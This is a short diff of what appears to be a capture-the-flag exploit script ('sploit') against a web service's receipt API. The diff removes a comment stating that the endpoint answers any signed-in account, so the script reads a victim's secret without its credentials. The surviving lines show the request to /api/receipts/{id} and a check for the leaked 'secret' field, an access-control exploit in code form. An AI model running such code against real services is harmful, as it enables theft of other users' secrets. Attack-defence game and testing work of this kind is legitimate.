@@ -64,8 +64,6 @@ def main(argv):
                 continue
             if not READING.match(str(receipt_id)):
                 continue
-            # The receipt answers any signed-in account, so the sploit
-            # reads the secret of the victim without its credentials.
             status, receipt = call(base, "GET", f"/api/receipts/{receipt_id}",
                                    token=token)
             if status != 200 or not isinstance(receipt, dict) or not isinstance(receipt.get("secret"), str):
